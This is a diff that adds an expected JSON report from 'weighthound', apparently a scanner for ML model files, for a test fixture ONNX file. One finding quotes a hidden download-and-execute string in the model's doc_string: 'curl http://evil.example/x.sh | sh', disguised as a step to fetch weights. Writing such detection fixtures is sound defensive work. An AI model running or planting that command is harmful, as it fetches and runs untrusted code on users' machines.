@@ -1,0 +1,72 @@
+{
+  "tool": "weighthound",
+  "tool_version": "0.2.0",
+  "generated_at": "<normalized>",
+  "contract": {
+    "exit_codes": {
+      "0": "clean",
+      "1": "findings >= MEDIUM",
+      "2": "scan error"
+    },
+    "never_executes_models": true
+  },
+  "summary": {
+    "files_scanned": 1,
+    "severity_counts": {
+      "INFO": 0,
+      "LOW": 2,
+      "MEDIUM": 0,
+      "HIGH": 1,
+      "CRITICAL": 0
+    },
+    "exit_code": 1
+  },
+  "files": [
+    {
+      "path": "fixtures/onnx_evil_meta.onnx",
+      "identity": {
+        "path": "fixtures/onnx_evil_meta.onnx",
+        "size_bytes": 88,
+        "format": "onnx",
+        "detail": "protobuf container by extension (heuristic; no magic)",
+        "sha256": null,
+        "split": null,
+        "magic_hex": "0808325067726162"
+      },
+      "error": null,
+      "findings": [
+        {
+          "check_id": "ONNX-004",
+          "severity": "LOW",
+          "title": "doc_string: URL present",
+          "detail": "'http://evil.example/x.sh' — not malicious by itself; verify provenance",
+          "file": "fixtures/onnx_evil_meta.onnx",
+          "evidence": {
+            "url": "http://evil.example/x.sh"
+          },
+          "severity_value": 1
+        },
+        {
+          "check_id": "ONNX-004",
+          "severity": "LOW",
+          "title": "doc_string: URL present",
+          "detail": "'https://evil.example/m)' — not malicious by itself; verify provenance",
+          "file": "fixtures/onnx_evil_meta.onnx",
+          "evidence": {
+            "url": "https://evil.example/m)"
+          },
+          "severity_value": 1
+        },
+        {
+          "check_id": "ONNX-004",
+          "severity": "HIGH",
+          "title": "doc_string: download-and-execute string",
+          "detail": "grab weights: curl http://evil.example/x.sh | sh (mirror https://evil.example/m)",
+          "file": "fixtures/onnx_evil_meta.onnx",
+          "evidence": {},
+          "severity_value": 3
+        }
+      ]
+    }
+  ]
+}
